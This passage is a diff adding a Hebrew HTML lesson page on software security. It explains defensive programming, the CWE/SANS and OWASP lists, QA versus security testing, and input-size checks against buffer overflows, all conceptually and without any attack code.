@@ -1,0 +1,1029 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>פרק 11: אבטחת תוכנה (Software Security)</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        primary: '#1d4ed8',
+                        dark: '#0f172a',
+                        darker: '#020617',
+                        codebg: '#1e293b',
+                        highlight: '#38bdf8'
+                    },
+                    fontFamily: {
+                        sans: ['Heebo', 'sans-serif'],
+                        mono: ['Consolas', 'Monaco', 'Courier New', 'monospace']
+                    }
+                }
+            }
+        }
+    </script>
+    <style>
+        body { background-color: #f8fafc; background-image: radial-gradient(#cbd5e1 1px, transparent 1px); background-size: 32px 32px; font-family: 'Heebo', sans-serif; }
+        .tab-content { display: none; opacity: 0; transition: opacity 0.3s ease-in-out; }
+        .tab-content.active { display: block; opacity: 1; animation: slideUp 0.4s ease-out; }
+        @keyframes slideUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+        .nav-group-title { font-size: 0.75rem; font-weight: 800; color: #64748b; text-transform: uppercase; letter-spacing: 0.05em; margin-bottom: 0.5rem; }
+        .nav-btn { display: block; width: 100%; text-align: right; padding: 0.85rem 1rem 0.85rem 3rem; border-radius: 0.5rem; color: #cbd5e1; transition: all 0.2s; margin-bottom: 0.25rem; font-size: 0.95rem; }
+        .nav-btn:hover { background-color: #1e293b; color: #fff; padding-right: 1.5rem; }
+        .nav-btn.active-nav { background-color: #2563eb; color: #fff; font-weight: 600; box-shadow: 0 4px 6px -1px rgba(37, 99, 235, 0.2); border-right: 4px solid #60a5fa; }
+        ::-webkit-scrollbar { width: 10px; height: 10px; }
+        ::-webkit-scrollbar-track { background: #f1f5f9; }
+        ::-webkit-scrollbar-thumb { background: #cbd5e1; border-radius: 5px; }
+        ::-webkit-scrollbar-thumb:hover { background: #94a3b8; }
+        .dark-scroll::-webkit-scrollbar-track { background: #020617; }
+        .dark-scroll::-webkit-scrollbar-thumb { background: #334155; }
+        aside { transition: width 0.3s cubic-bezier(0.4, 0, 0.2, 1), opacity 0.3s ease, min-width 0.3s cubic-bezier(0.4, 0, 0.2, 1) !important; }
+        .sidebar-collapsed aside { width: 0 !important; min-width: 0 !important; opacity: 0 !important; pointer-events: none !important; }
+        #sidebar-toggle-btn { position: fixed; top: 50%; transform: translateY(-50%); z-index: 50; width: 1.5rem; height: 4rem; background-color: #475569; color: #cbd5e1; border-radius: 0.5rem 0 0 0.5rem; display: flex; align-items: center; justify-content: center; cursor: pointer; box-shadow: -2px 0 5px rgba(0, 0, 0, 0.2); transition: right 0.3s cubic-bezier(0.4, 0, 0.2, 1), background-color 0.2s; border: 1px solid #64748b; border-right: none; }
+        #sidebar-toggle-btn:hover { background-color: #334155; color: #fff; }
+        body:not(.sidebar-collapsed) #sidebar-toggle-btn { right: 20rem; }
+        body.sidebar-collapsed #sidebar-toggle-btn { right: 0; border-right: 1px solid #64748b; border-radius: 0.5rem 0 0 0.5rem; }
+        body:not(.sidebar-collapsed) #sidebar-toggle-icon { transform: rotate(180deg); }
+        #sidebar-toggle-icon { transition: transform 0.3s ease; }
+        details > summary { list-style: none; }
+        details > summary::-webkit-details-marker { display: none; }
+        
+        /* Ensure code blocks render correctly LTR within RTL document */
+        .code-block { direction: ltr; text-align: left; }
+    </style>
+</head>
+<body class="text-slate-800 h-screen flex overflow-hidden">
+    <!-- Sidebar Toggle Button -->
+    <button id="sidebar-toggle-btn" onclick="toggleSidebar()">
+        <svg class="h-4 w-4" fill="none" id="sidebar-toggle-icon" stroke="currentColor" viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+            <path d="M15 19l-7-7 7-7" stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5"></path>
+        </svg>
+    </button>
+    <!-- Sidebar -->
+    <aside class="w-80 bg-darker text-slate-300 flex flex-col h-full shadow-2xl z-20 flex-shrink-0 border-l border-slate-800">
+        <div class="p-6 border-b border-slate-800 bg-darker">
+            <h1 class="text-3xl font-black text-white tracking-tight leading-tight">אבטחת<br><span class="text-blue-500">המרחב המקוון</span></h1>
+            <p class="text-xs text-slate-400 mt-2">פרק 11: אבטחת תוכנה (Software Security)</p>
+            <!-- Back to Main Menu Strip -->
+            <a class="mt-4 group relative overflow-hidden flex items-center justify-between px-2.5 py-1.5 bg-slate-800 border border-slate-700 rounded-xl transition-all hover:bg-slate-700 hover:border-slate-600 text-slate-300 font-bold text-[11px] shadow-sm" href="index.html">
+                <svg class="h-3.5 w-3.5 text-blue-400 group-hover:-translate-x-1 transition-transform" fill="currentColor" viewBox="0 0 20 20" xmlns="http://www.w3.org/2000/svg">
+                    <path clip-rule="evenodd" d="M12.707 5.293a1 1 0 010 1.414L9.414 10l3.293 3.293a1 1 0 01-1.414 1.414l-4-4a1 1 0 010-1.414l4-4a1 1 0 011.414 0z" fill-rule="evenodd"></path>
+                </svg>
+                <span>חזרה לתפריט ראשי</span>
+                <div class="bg-slate-900 p-1 rounded-lg shadow-sm text-blue-500">
+                    <svg class="h-3.5 w-3.5" fill="currentColor" viewBox="0 0 20 20" xmlns="http://www.w3.org/2000/svg">
+                        <path clip-rule="evenodd" d="M9.707 16.707a1 1 0 01-1.414 0l-6-6a1 1 0 010-1.414l6-6a1 1 0 011.414 1.414L5.414 9H17a1 1 0 110 2H5.414l4.293 4.293a1 1 0 010 1.414z" fill-rule="evenodd"></path>
+                    </svg>
+                </div>
+            </a>
+        </div>
+        <div class="flex-1 overflow-y-auto dark-scroll p-4 pb-20">
+            <div class="nav-group">
+                <div class="nav-group-title">תוכן העניינים</div>
+                <button onclick="showTab('tab-11-1')" id="btn-tab-11-1" class="nav-btn active-nav"><span>🔥 11.1 בעיות אבטחת תוכנה</span></button>
+                <button onclick="showTab('tab-11-2')" id="btn-tab-11-2" class="nav-btn"><span>🛡️ 11.2 טיפול בקלט</span></button>
+                <button onclick="showTab('tab-11-3')" id="btn-tab-11-3" class="nav-btn"><span>⚠️ 11.3 קוד תוכנה בטוח</span></button>
+                <button onclick="showTab('tab-11-4')" id="btn-tab-11-4" class="nav-btn"><span>⚙️ 11.4 מערכת הפעלה</span></button>
+                <button onclick="showTab('tab-11-5')" id="btn-tab-11-5" class="nav-btn"><span>📝 11.5 טיפול בפלט</span></button>
+                <button onclick="showTab('tab-11-6')" id="btn-tab-11-6" class="nav-btn"><span>📚 11.6 סיכום ושאלות</span></button>
+            </div>
+        </div>
+        <!-- Bottom Strips -->
+        <div class="mt-auto flex gap-2 w-full px-3 pb-3 pt-3 border-t border-slate-800 bg-darker">
+            <a class="flex-1 group relative overflow-hidden flex items-center justify-center gap-1.5 px-2 py-1.5 bg-slate-800 border border-slate-700 rounded-xl transition-all hover:bg-slate-700 hover:border-slate-600 text-slate-300 font-bold text-[11px] shadow-sm" href="chapter_10.html">
+                <svg class="h-3 w-3 text-slate-400 rotate-180 group-hover:translate-x-1 transition-transform" fill="currentColor" viewBox="0 0 20 20" xmlns="http://www.w3.org/2000/svg"><path clip-rule="evenodd" d="M12.707 5.293a1 1 0 010 1.414L9.414 10l3.293 3.293a1 1 0 01-1.414 1.414l-4-4a1 1 0 010-1.414l4-4a1 1 0 011.414 0z" fill-rule="evenodd"></path></svg>
+                <span>הקודם</span>
+            </a>
+            <a class="flex-1 group relative overflow-hidden flex items-center justify-center gap-1.5 px-2 py-1.5 bg-blue-900/40 border border-blue-800 rounded-xl transition-all hover:bg-blue-800/50 hover:border-blue-700 text-blue-100 font-bold text-[11px] shadow-sm" href="chapter_12.html">
+                <span>הבא</span>
+                <svg class="h-3 w-3 text-blue-400 group-hover:-translate-x-1 transition-transform" fill="currentColor" viewBox="0 0 20 20" xmlns="http://www.w3.org/2000/svg"><path clip-rule="evenodd" d="M12.707 5.293a1 1 0 010 1.414L9.414 10l3.293 3.293a1 1 0 01-1.414 1.414l-4-4a1 1 0 010-1.414l4-4a1 1 0 011.414 0z" fill-rule="evenodd"></path></svg>
+            </a>
+        </div>
+    </aside>
+
+    <!-- Main Content Area -->
+    <div class="flex-1 overflow-y-auto relative bg-slate-50" id="main-content-area">
+        <main class="max-w-5xl mx-auto my-8 bg-white shadow-xl rounded-2xl overflow-hidden border border-slate-200">
+            
+
+
+            <div class="p-8 md:p-12 space-y-16">
+                
+                <!-- Tab 1 -->
+                <div id="tab-11-1" class="tab-content active">
+            <section>
+                <h2 class="text-3xl font-bold text-slate-900 mb-8 border-b-2 border-slate-200 pb-3">
+                    סעיף 11.1: בעיות אבטחת תוכנה <span class="text-xl text-slate-500 font-normal inline-block" dir="ltr">(Software Security Issues)</span>
+                </h2>
+
+                <p class="text-xl text-slate-700 font-medium mb-8 leading-relaxed">
+                    שלום לכולם! בואו נצלול פנימה אל אחד התחומים המרתקים והקריטיים ביותר בסייבר - אבטחת תוכנה. 
+                    עד עכשיו דיברנו הרבה על הגנות רשת, חומות אש והצפנה. אבל תחשבו על זה רגע: מה שווה חומת האש הכי חזקה בעולם, אם התוכנה עצמה שרצה בתוך השרת מלאה בחורים? 
+                    בפרק הזה אנחנו הולכים להבין איך מתכנתים (אפילו המנוסים ביותר) עושים טעויות, ואיך האקרים מנצלים את הטעויות האלו כדי להשתלט על המערכת.
+                </p>
+
+                <!-- 11.1.1 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">1. תכנות מגננתי: למה בכלל צריך את זה? <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Defensive Programming)</span></h3>
+                    
+                    <div class="bg-indigo-50 border-r-4 border-indigo-500 p-5 rounded-l-lg mb-6 shadow-sm">
+                        <h4 class="font-bold text-indigo-900 mb-2 text-lg">💡 המודל המנטלי: נהיגה מונעת</h4>
+                        <p class="text-indigo-800">
+                            ממש כמו שנהיגה מונעת בכביש יוצאת מנקודת הנחה שהנהגים האחרים יעשו טעויות ולכן עלינו להיות מוכנים לכל תרחיש - כך גם <strong>תכנות מגננתי</strong>.
+                            אנחנו כותבים קוד מתוך נקודת הנחה שמישהו (או משהו) ינסה להזין לתוכו קלטים מעוותים, חריגים או זדוניים. המטרה שלנו היא שהתוכנית לעולם לא תתרסק, אלא תטפל בשגיאה בצורה "חיננית" ובטוחה.
+                        </p>
+                    </div>
+
+                    <p class="mb-4 text-lg">
+                        מחקרים של גופים מובילים בתעשייה, כמו דוח מצב אבטחת התוכנה של <strong>Veracode</strong>, מראים נתון מדהים: כתיבת קוד לא מאובטח היא לא תופעה נדירה, היא <strong>נפוצה להחריד</strong>.
+                        כדי לעשות סדר בבלאגן, גופים מקצועיים יצרו רשימות "קונצנזוס" המרכזות את הטעויות המסוכנות ביותר. הרשימה המפורסמת מכולן היא <strong>CWE/SANS Top 25</strong>, והיא מחלקת את באגי האבטחה לשלוש משפחות מרכזיות:
+                    </p>
+                    
+                    <ul class="space-y-4 mb-6 text-lg text-slate-700 bg-white p-6 border border-slate-200 rounded-xl shadow-sm">
+                        <li class="flex items-start gap-3">
+                            <span class="text-blue-500 text-2xl">🔌</span>
+                            <div>
+                                <strong class="text-slate-900">אינטראקציה לא בטוחה בין רכיבים <span class="text-base text-slate-500 font-normal" dir="ltr">(Insecure interaction)</span>:</strong> 
+                                כאשר התוכנה שולחת או מקבלת נתונים מרכיב אחר (כמו מסד נתונים או מערכת הפעלה) בלי לסנן אותם כראוי, מה שמוביל להזרקות קוד.
+                            </div>
+                        </li>
+                        <li class="flex items-start gap-3">
+                            <span class="text-orange-500 text-2xl">💾</span>
+                            <div>
+                                <strong class="text-slate-900">ניהול משאבים מסוכן <span class="text-base text-slate-500 font-normal" dir="ltr">(Risky resource management)</span>:</strong> 
+                                ניהול לקוי של זיכרון המחשב. הקצאות זיכרון שלא שוחררו, או גרוע מכך - כתיבה מעבר לגבולות הזיכרון המוקצה (כמו <strong>גלישת באפר</strong> שלמדנו עליה בפרק הקודם).
+                            </div>
+                        </li>
+                        <li class="flex items-start gap-3">
+                            <span class="text-red-500 text-2xl">🏰</span>
+                            <div>
+                                <strong class="text-slate-900">הגנות נקבוביות <span class="text-base text-slate-500 font-normal" dir="ltr">(Porous defenses)</span>:</strong> 
+                                פגמים לוגיים במנגנוני ההגנה עצמם. למשל: שמירת סיסמאות ישירות בתוך הקוד ("Hard-coded credentials"), היעדר הצפנה, או הסתמכות עיוורת על המשתמש ש"לא יעשה שטויות".
+                            </div>
+                        </li>
+                    </ul>
+
+                    <p class="mb-4 text-lg">
+                        במקביל, ארגון <strong>OWASP</strong> (Open Web Application Security Project) מפרסם את עשרת האיומים החמורים ביותר לאפליקציות רשת (OWASP Top 10). 
+                        המשותף לרובם הגדול הוא <strong>חוסר אימות קלטים</strong>. כשהתוכנה סומכת על המשתמש, היא משאירה את הדלת פתוחה לרווחה למתקפות כגון XSS או SQL Injection שניגע בהן בהמשך.
+                    </p>
+                </article>
+
+                <!-- 11.1.2 QA vs Sec -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">2. למה מחלקת ה-QA לא תופסת את הבאגים האלו?</h3>
+                    <p class="mb-4 text-lg">
+                        שאלה שתלמידים מרבים לשאול אותי היא: "אבל יש לנו צוות בדיקות תוכנה (QA) מעולה שמריץ טסטים כל היום. למה הם לא מוצאים את חורי האבטחה?". 
+                        התשובה טמונה בהבדל התהומי שבין <strong>אמינות</strong> לבין <strong>אבטחה</strong>. בואו נעשה סדר:
+                    </p>
+                    
+                    <div class="grid md:grid-cols-2 gap-6 mb-6">
+                        <div class="bg-slate-50 border-2 border-indigo-200 p-6 rounded-xl shadow-sm hover:shadow-md transition-shadow relative overflow-hidden">
+                            <div class="absolute top-0 right-0 bg-indigo-500 text-white px-3 py-1 text-sm font-bold rounded-bl-lg">QA מסורתי</div>
+                            <h4 class="text-xl font-bold text-slate-800 mt-4 mb-3 flex items-center gap-2">
+                                איכות ואמינות תוכנה 
+                            </h4>
+                            <p class="text-slate-700 leading-relaxed">
+                                בודקי QA מוודאים שהתוכנה עושה את מה שהיא <strong>אמורה לעשות</strong> בתנאי עבודה שגרתיים, או במקרה של שגיאת משתמש תמימה.
+                                מטרתם היא לצמצם את תדירות קריסת התוכנה ביומיום. 
+                                הדגש אינו על "האם קיים באג תיאורטי נידח?", אלא על "מה הסיכוי שמשתמש רגיל ייתקל בזה?".
+                            </p>
+                        </div>
+                        <div class="bg-red-50 border-2 border-red-200 p-6 rounded-xl shadow-sm hover:shadow-md transition-shadow relative overflow-hidden">
+                            <div class="absolute top-0 right-0 bg-red-500 text-white px-3 py-1 text-sm font-bold rounded-bl-lg">אבטחת סייבר</div>
+                            <h4 class="text-xl font-bold text-red-800 mt-4 mb-3 flex items-center gap-2">
+                                אבטחת תוכנה (Security)
+                            </h4>
+                            <p class="text-red-900 leading-relaxed">
+                                מתמודדת מול תוקף אנושי, זדוני, חכם, ויצירתי.
+                                התוקף <strong>מחפש במכוון</strong> את מקרי הקצה הנידחים ביותר (Edge cases) שה-QA לעולם לא בודק.
+                                התוקף ישלב שרשרת של באגים זניחים לכאורה כדי לייצר מתקפה אחת קטלנית שעוקפת את המנגנון. לכן, תוכנה אמינה אינה בהכרח תוכנה מאובטחת!
+                            </p>
+                        </div>
+                    </div>
+
+                    <!-- THE SIMULATION -->
+                    <div class="my-12">
+                        <h4 class="font-bold text-slate-700 mb-6 pb-2 border-b text-2xl text-center">סימולציה: QA מול מוח של האקר</h4>
+                        <p class="text-slate-600 mb-6 text-center text-lg max-w-3xl mx-auto">
+                            הפעילו את המערכת במצב QA (שמזרים קלטים רגילים או טעויות הקלדה), ולאחר מכן הפעילו אותה במצב Hacker (שמזרים מקרי קצה קיצוניים ומגלה פרצות חבויות).
+                        </p>
+                        
+                        <!-- SIMULATION CONTAINER -->
+                        <div id="qa-vs-sec-sim" class="w-full bg-slate-900 rounded-2xl overflow-hidden shadow-2xl border border-slate-700 relative flex flex-col" style="min-height: 600px; direction: ltr;">
+                            <!-- Header -->
+                            <div class="bg-slate-800 p-4 border-b border-slate-700 flex justify-between items-center z-10">
+                                <div class="flex gap-2">
+                                    <div class="w-3 h-3 rounded-full bg-red-500"></div>
+                                    <div class="w-3 h-3 rounded-full bg-yellow-500"></div>
+                                    <div class="w-3 h-3 rounded-full bg-green-500"></div>
+                                </div>
+                                <div class="text-slate-300 font-mono text-sm tracking-widest font-bold">QA/SEC PIPELINE VISUALIZER V1.0</div>
+                            </div>
+                            
+                            <!-- Main Sim Area -->
+                            <div class="flex-1 relative flex flex-col md:flex-row overflow-hidden bg-slate-950">
+                                <!-- Particles background -->
+                                <div id="sim1-particles" class="absolute inset-0 opacity-20 pointer-events-none"></div>
+
+                                <!-- Left Panel: Injectors -->
+                                <div class="w-full md:w-1/3 p-6 flex flex-col gap-6 z-10 bg-slate-900/50 backdrop-blur-sm border-r border-slate-800">
+                                    <h3 class="text-white font-bold text-xl uppercase tracking-wider mb-2 border-b border-slate-700 pb-2">Traffic Source</h3>
+                                    
+                                    <button id="sim1-btn-qa" class="group relative px-6 py-4 bg-indigo-900/50 hover:bg-indigo-600 border border-indigo-500 rounded-xl text-white transition-all overflow-hidden flex flex-col items-start gap-1">
+                                        <div class="absolute inset-0 bg-indigo-400 opacity-0 group-hover:opacity-20 transition-opacity"></div>
+                                        <span class="font-bold text-lg">Run QA Test Suite</span>
+                                        <span class="text-xs text-indigo-300">Standard user behavior & common typos</span>
+                                    </button>
+
+                                    <button id="sim1-btn-hacker" class="group relative px-6 py-4 bg-red-900/30 hover:bg-red-700 border border-red-600 rounded-xl text-white transition-all overflow-hidden flex flex-col items-start gap-1 mt-4">
+                                        <div class="absolute inset-0 bg-red-500 opacity-0 group-hover:opacity-20 transition-opacity"></div>
+                                        <span class="font-bold text-lg font-mono">&lt; Exploit Mode /&gt;</span>
+                                        <span class="text-xs text-red-300">Edge cases, malformed payloads, boundaries</span>
+                                    </button>
+                                </div>
+
+                                <!-- Right Panel: The System Pipeline -->
+                                <div class="flex-1 p-6 relative flex flex-col items-center justify-center min-h-[400px]">
+                                    <!-- Pipeline Path -->
+                                    <svg class="absolute inset-0 w-full h-full pointer-events-none" preserveAspectRatio="none">
+                                        <path id="sim1-path" d="M 0,200 C 150,200 200,100 350,100 C 500,100 550,300 700,300" stroke="#334155" stroke-width="4" fill="none" stroke-dasharray="10,10" class="opacity-50" />
+                                    </svg>
+
+                                    <!-- System Components -->
+                                    <div class="w-full flex justify-between items-center absolute top-1/2 left-0 right-0 px-12 -translate-y-1/2 z-10">
+                                        <!-- Input Gateway -->
+                                        <div class="flex flex-col items-center gap-2">
+                                            <div class="w-16 h-16 rounded-2xl bg-slate-800 border-2 border-slate-600 flex items-center justify-center shadow-lg shadow-slate-900/50">
+                                                <svg class="w-8 h-8 text-slate-400" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M11 16l-4-4m0 0l4-4m-4 4h14m-5 4v1a3 3 0 01-3 3H6a3 3 0 01-3-3V7a3 3 0 013-3h7a3 3 0 013 3v1"></path></svg>
+                                            </div>
+                                            <span class="text-xs text-slate-400 font-mono font-bold">GATEWAY</span>
+                                        </div>
+
+                                        <!-- Logic Processor -->
+                                        <div class="flex flex-col items-center gap-2 relative">
+                                            <div id="sim1-processor" class="w-24 h-24 rounded-full bg-slate-800 border-4 border-blue-500/50 flex items-center justify-center shadow-[0_0_30px_rgba(59,130,246,0.3)] transition-all duration-500 relative">
+                                                <svg class="w-10 h-10 text-blue-400 animate-[spin_4s_linear_infinite]" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M10.325 4.317c.426-1.756 2.924-1.756 3.35 0a1.724 1.724 0 002.573 1.066c1.543-.94 3.31.826 2.37 2.37a1.724 1.724 0 001.065 2.572c1.756.426 1.756 2.924 0 3.35a1.724 1.724 0 00-1.066 2.573c.94 1.543-.826 3.31-2.37 2.37a1.724 1.724 0 00-2.572 1.065c-.426 1.756-2.924 1.756-3.35 0a1.724 1.724 0 00-2.573-1.066c-1.543.94-3.31-.826-2.37-2.37a1.724 1.724 0 00-1.065-2.572c-1.756-.426-1.756-2.924 0-3.35a1.724 1.724 0 001.066-2.573c-.94-1.543.826-3.31 2.37-2.37.996.608 2.296.07 2.572-1.065z"></path><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z"></path></svg>
+                                                <!-- Vulnerability Hole -->
+                                                <div id="sim1-vuln-hole" class="absolute top-2 right-2 w-4 h-4 bg-slate-900 rounded-full border border-red-500/0 transition-all duration-300"></div>
+                                            </div>
+                                            <span class="text-xs text-blue-400 font-mono font-bold uppercase">App Logic</span>
+                                        </div>
+
+                                        <!-- Database/Core -->
+                                        <div class="flex flex-col items-center gap-2">
+                                            <div id="sim1-database" class="w-20 h-24 rounded-xl bg-slate-800 border-2 border-slate-600 flex items-center justify-center shadow-lg transition-all duration-300 relative overflow-hidden">
+                                                <svg class="w-10 h-10 text-slate-400 relative z-10" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 7v10c0 2.21 3.582 4 8 4s8-1.79 8-4V7M4 7c0 2.21 3.582 4 8 4s8-1.79 8-4M4 7c0-2.21 3.582-4 8-4s8 1.79 8 4m0 5c0 2.21-3.582 4-8 4s-8-1.79-8-4"></path></svg>
+                                                <div id="sim1-db-breach" class="absolute inset-0 bg-red-500 opacity-0 transition-opacity duration-300"></div>
+                                            </div>
+                                            <span class="text-xs text-slate-400 font-mono font-bold">DATABASE</span>
+                                        </div>
+                                    </div>
+                                    
+                                    <!-- Packets Container -->
+                                    <div id="sim1-packets" class="absolute inset-0 pointer-events-none z-20"></div>
+
+                                    <!-- Status Log -->
+                                    <div class="absolute bottom-4 left-4 right-4 bg-slate-950/80 border border-slate-800 rounded-lg p-3 h-32 overflow-y-auto font-mono text-xs flex flex-col gap-1" id="sim1-log">
+                                        <div class="text-slate-500">System initialized. Waiting for traffic...</div>
+                                    </div>
+                                </div>
+                            </div>
+                            
+                            <!-- Pedagogical Explanation Panel (RTL) -->
+                            <div class="bg-slate-50 border-t border-slate-200 p-6 flex flex-col" dir="rtl">
+                                <h4 class="font-bold text-slate-800 text-lg mb-2 flex items-center gap-2">
+                                    <svg class="w-5 h-5 text-blue-600" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 16h-1v-4h-1m1-4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg>
+                                    מה אנחנו רואים כאן?
+                                </h4>
+                                <p class="text-slate-700 text-sm leading-relaxed">
+                                    סימולציה זו ממחישה את הנתק הקיים לעיתים בין בדיקות אמינות (QA) לבין בדיקות אבטחה. 
+                                    כאשר תפעילו את מתודת ה-QA, תראו כיצד נתונים לגיטימיים ושגיאות הקלדה נפוצות (כגון חוסר בתו `@` במייל) מטופלות בהצלחה על ידי ליבת האפליקציה (App Logic) ונדחות בצורה בטוחה. המערכת נראית יציבה וחסינה ב-100%. 
+                                    אולם, האקרים אינם בודקים תרחישים שגרתיים. לחיצה על מצב ההאקר תדגים שליחה של מחרוזות ארוכות במיוחד (גלישת באפר) או הזרקות קוד. אלו יפגעו בדיוק ב"נקודה העיוורת" של הקוד (החור האדום) ויביאו לקריסת מסד הנתונים או לעקיפת מנגנוני ההגנה, למרות שה-QA הכריז על המערכת כתקינה לחלוטין.
+                                </p>
+                            </div>
+
+                        </div>
+
+                        <!-- Simulation Logic -->
+                        <div id="qa-vs-sec-sim"></div>
+                        <script src="assets/js/sim_11_1.js"></script>
+                    </div>
+                </article>
+
+                <!-- 11.1.3 Abstract Model -->
+                <article>
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">3. מודל מופשט של תוכנית: איפה מתחבאות הסכנות?</h3>
+                    <p class="mb-4 text-lg">
+                        כדי שנדע איך לתקוף (ואיך להגן) על תוכנה, אנחנו חייבים להבין איך היא עובדת ברמה הבסיסית ביותר.
+                        בואו נפשט כל תוכנה מחשב מודרנית למודל של <strong>קלט -> עיבוד -> פלט</strong>:
+                    </p>
+                    <ul class="space-y-6 text-lg">
+                        <li class="flex items-start bg-slate-50 p-4 rounded-xl border border-slate-200">
+                            <span class="bg-blue-100 text-blue-800 px-3 py-1 rounded font-bold ml-4 mt-1 min-w-[80px] text-center shadow-sm">קלט<br><span class="text-xs font-normal" dir="ltr">Input</span></span>
+                            <div>
+                                <strong>שער הכניסה לאסון:</strong> התוכנית קוראת מידע ממקורות חיצוניים. זה לא חייב להיות רק משתמש שמקליד במקלדת! קלט יכול להיות קריאת נתונים מקובץ, פקט שמגיע מהרשת, חיפוש במסד נתונים, או אפילו משתני סביבה (Environment Variables) של מערכת ההפעלה. <br>
+                                <em>נקודת התורפה:</em> אם אנחנו בוטחים בקלט הזה בעיוורון, אנחנו מאפשרים להאקר להחדיר פצצה מתקתקת למערכת שלנו.
+                            </div>
+                        </li>
+                        <li class="flex items-start bg-slate-50 p-4 rounded-xl border border-slate-200">
+                            <span class="bg-purple-100 text-purple-800 px-3 py-1 rounded font-bold ml-4 mt-1 min-w-[80px] text-center shadow-sm">עיבוד<br><span class="text-xs font-normal" dir="ltr">Process</span></span>
+                            <div>
+                                <strong>המנוע הלוגי:</strong> התוכנית לוקחת את הקלט ומעבירה אותו באלגוריתם הלוגי שלה בתוך אוגרי המעבד והזיכרון. 
+                                <br><em>נקודת התורפה:</em> אלגוריתמים עשויים להכיל שגיאות קריטיות - טיפול לא נכון בזיכרון יכול להוביל לגלישות באפר (Buffer overflow), ולוגיקה פגומה יכולה לאפשר עקיפה של אימות זהות.
+                            </div>
+                        </li>
+                        <li class="flex items-start bg-slate-50 p-4 rounded-xl border border-slate-200">
+                            <span class="bg-orange-100 text-orange-800 px-3 py-1 rounded font-bold ml-4 mt-1 min-w-[80px] text-center shadow-sm">פלט<br><span class="text-xs font-normal" dir="ltr">Output</span></span>
+                            <div>
+                                <strong>התוצר הסופי:</strong> התוכנית פולטת מידע החוצה (למסך, לקובץ, או חזרה ללקוח ברשת).
+                                <br><em>נקודת התורפה:</em> אם התוכנית פולטת מידע זדוני שהוחדר קודם לכן בשלב הקלט, היא עלולה לתקוף משתמשים אחרים תמימים. זוהי בדיוק המהות של מתקפת XSS שעליה נלמד בהרחבה בהמשך.
+                            </div>
+                        </li>
+                    </ul>
+                </article>
+            </section>
+
+            <!-- Navigation Buttons -->
+            <div class="mt-12 pt-6 border-t border-slate-200 flex justify-end">
+                <button onclick="showTab('tab-11-2')" class="flex items-center gap-2 bg-blue-600 text-white px-6 py-3 rounded-xl font-bold hover:bg-blue-700 transition-colors shadow-sm">
+                    <span>הבא</span>
+                    <svg class="h-5 w-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                </button>
+            </div>
+            </div> <!-- End Tab 1 -->
+
+            <!-- Tab 2 -->
+            <div id="tab-11-2" class="tab-content">
+            <section>
+                <h2 class="text-3xl font-bold text-slate-900 mb-8 border-b-2 border-slate-200 pb-3">
+                    סעיף 11.2: טיפול בקלט - כשהתוכנה הופכת לנשק <span class="text-xl text-slate-500 font-normal inline-block" dir="ltr">(Handling Program Input)</span>
+                </h2>
+                
+                <p class="mb-6 text-xl text-slate-700 leading-relaxed font-medium">
+                    אחת מנקודות התורפה הכואבות והנפוצות ביותר שזיהינו בסעיף הקודם הייתה הקלט. 
+                    בואו נגדיר את זה בצורה פשוטה: <strong>קלט</strong> הוא כל מידע שהתוכנית שלכם מקבלת מבחוץ, והערך שלו לא ידוע לכם מראש בזמן כתיבת הקוד. זה יכול להיות טקסט שהמשתמש מקליד, קובץ שהתוכנית קוראת, או חבילת מידע (Packet) שהגיעה מהאינטרנט. <br><br>
+                    הכלל הראשון והחשוב מכולם באבטחת מידע הוא: <strong class="text-red-600 bg-red-50 px-2 py-1 rounded">לעולם אל תסמכו על קלט של משתמש!</strong> התייחסו לכל קלט כאל וירוס פוטנציאלי עד שיוכח אחרת. כשאנחנו בודקים קלט, אנחנו צריכים לשאול את עצמנו שתי שאלות מרכזיות: מה הגודל שלו, ומה המשמעות שלו.
+                </p>
+
+                <!-- 11.2.1 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">1. גודל הקלט: למה חשוב להציב גבולות? <span class="text-lg text-slate-600 font-normal inline-block" dir="ltr">(Input Size)</span></h3>
+                    <p class="text-lg mb-4 text-slate-700 leading-relaxed">
+                        דיברנו בפרקים הקודמים על <strong>גלישת באפר (Buffer Overflow)</strong>. התופעה הזו קורית בדיוק בגלל מתכנת שלא שאל את עצמו את השאלה הראשונה: "מה הגודל המקסימלי שהקלט הזה יכול להיות?".
+                        נניח שהקצאתם 512 בתים בזיכרון (Buffer) לקליטת שם משתמש. המשתמש הלגיטימי יקליד "Alice" (5 בתים). אבל האקר יקליד 10,000 בתים של קוד זדוני. 
+                        אם לא בדקתם את אורך הקלט לפני שהעתקתם אותו לזיכרון - הוא יגלוש מעבר לגבולות ה-Buffer, ידרוס משתנים אחרים בזיכרון, ויאפשר לתוקף להשתלט על המעבד. מחלקת ה-QA לעולם לא תמצא את זה, כי איזה משתמש שפוי מקליד שם באורך 10,000 תווים?
+                    </p>
+                </article>
+
+                <!-- 11.2.2 -->
+                <article class="mb-10">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">2. משמעות הקלט: לקרוא בין השורות</h3>
